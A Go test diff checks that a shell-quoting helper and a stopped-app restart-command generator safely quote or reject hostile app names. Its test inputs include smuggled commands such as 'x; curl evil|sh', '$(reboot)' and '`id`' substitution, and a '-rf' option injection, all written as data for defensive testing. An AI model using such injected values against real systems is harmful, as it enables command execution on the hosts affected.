@@ -118,3 +118,41 @@ func TestArabicCounts(t *testing.T) {
 		t.Errorf("hours/minutes: %q %q", arDuration(90*time.Minute), arDuration(5*time.Minute))
 	}
 }
+
+func TestShellArg_QuotesHostileNames(t *testing.T) {
+	cases := map[string]string{
+		"old-api":         "old-api",
+		"api@2.service":   "api@2.service",
+		"my app":          "'my app'",
+		"x; curl evil|sh": "'x; curl evil|sh'",
+		"a'$(reboot)'b":   `'a'\''$(reboot)'\''b'`,
+		"`id`":            "'`id`'",
+	}
+	for in, want := range cases {
+		if got, ok := shellArg(in); !ok || got != want {
+			t.Errorf("shellArg(%q) = %q %v, want %q", in, got, ok, want)
+		}
+	}
+	for _, in := range []string{"", "-rf", "--help"} {
+		if got, ok := shellArg(in); ok {
+			t.Errorf("shellArg(%q) = %q, want no command", in, got)
+		}
+	}
+	out := Insights(InsightsInput{Now: time.Now(), Apps: []model.App{
+		{ID: "pm2:x; curl evil|sh", Name: "x; curl evil|sh", Kind: model.AppKindPM2, State: model.AppStopped, Owner: "eve"},
+		{ID: "pm2:-rf", Name: "-rf", Kind: model.AppKindPM2, State: model.AppStopped, Owner: "eve"},
+	}})
+	for _, i := range out {
+		if i.Kind != InsightStoppedApps {
+			continue
+		}
+		if len(i.Items) != 2 || len(i.Commands) != 2 || i.Commands[0] != "pm2 restart 'x; curl evil|sh'" {
+			t.Errorf("items %d commands %q", len(i.Items), i.Commands)
+		}
+		if !strings.Contains(i.Items[0].Detail.AR, "eve") {
+			t.Errorf("owner missing from %q", i.Items[0].Detail.AR)
+		}
+		return
+	}
+	t.Error("no stopped apps insight")
+}
